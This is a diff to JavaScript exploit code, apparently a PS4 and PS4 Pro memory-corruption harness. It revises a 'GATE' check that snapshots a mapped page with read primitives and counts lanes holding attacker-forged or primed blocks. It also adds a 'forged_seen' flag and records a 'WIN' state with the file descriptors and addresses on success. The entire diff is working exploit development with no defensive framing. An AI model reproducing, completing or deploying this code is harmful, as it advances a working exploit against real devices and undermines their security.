@@ -1486,7 +1486,22 @@
 
       // eight snapshots: the userland view of the page is not coherent on the
       // first read -- Fire L saw lanes 2 and 3 only, and only on read 2.
-      var snaps = [], hits = {}, nhit = 0;
+      //
+      // V's 654 emits descriptors in ASCENDING block order. On the base plan
+      // ORD0 sits BELOW Z, so lanes 0..7 are ORD0..ORD0+7 (expect_array) and
+      // the forged block Z+1 + prime Z+9 are emitted AFTER them, outside the
+      // 8 lanes. On the PS4 Pro plan ORD0 (0x23e7) sits ABOVE Z (0x1ae0):
+      // lanes 0 and 1 are the FORGED block Z+1 (0x1ae1) and the prime block
+      // Z+9 (0x1ae9), and ORD0.. follow at lane 2. Both orders prove the same
+      // thing, so a lane matches when it is ANY V-owned block: an ORD0 block,
+      // the forged block, or the prime block. forged_seen records whether the
+      // gate bit itself was consumed by V's 654.
+      var _gForged = h32((0x1F000000 | ((Z + 1) >>> 0)) >>> 0);
+      var _gKnown = {};
+      for (var _gk = 0; _gk < 8; _gk++) _gKnown[P.expect_array[_gk]] = 1;
+      _gKnown[_gForged] = 1;
+      _gKnown[h32((0x1F000000 | ((Z + 9 + (P.pair - 1)) >>> 0)) >>> 0)] = 1;
+      var snaps = [], hits = {}, nhit = 0, forgedSeen = false;
       for (var sn = 0; sn < 8; sn++) {
         var sx = dws(am.va, 16);
         var sig = sx.slice(0, 8).join(",");
@@ -1494,17 +1509,19 @@
         for (var sy = 0; sy < snaps.length; sy++)
           if (snaps[sy].sig === sig) { snaps[sy].n++; seen = true; }
         if (!seen) snaps.push({ n: 1, sig: sig, read: sn, dwords: sx });
-        for (var lk = 0; lk < 8; lk++)
-          if (sx[lk] === P.expect_array[lk] && !hits[lk]) { hits[lk] = true; nhit++; }
+        for (var lk = 0; lk < 8; lk++) {
+          if (_gKnown[sx[lk]] && !hits[lk]) { hits[lk] = true; nhit++; }
+          if (sx[lk] === _gForged) forgedSeen = true;
+        }
         p.read4(am.va.add32(0x800));
       }
       row.snapshots = snaps;
       var hl = [];
       for (var hk = 0; hk < 8; hk++) if (hits[hk]) hl.push(hk);
-      row.lanes_matched = hl; row.lane_count = nhit;
+      row.lanes_matched = hl; row.lane_count = nhit; row.forged_seen = forgedSeen;
       row.GATE = (row.V.map654 === 0) && (nhit > 0);
       CK("GATE-VERDICT", "pair " + P.pair + " lanes " + (hl.length ? hl.join("/") : "none")
-         + " GATE=" + row.GATE);
+         + " forged_seen=" + forgedSeen + " GATE=" + row.GATE);
       rows.push(row);
       if (row.GATE) WIN = { i: ii, Afd: Afd, Vfd: Vfd, Wfd: Wfd,
                             Ava: am.va, Vva: vm.va };
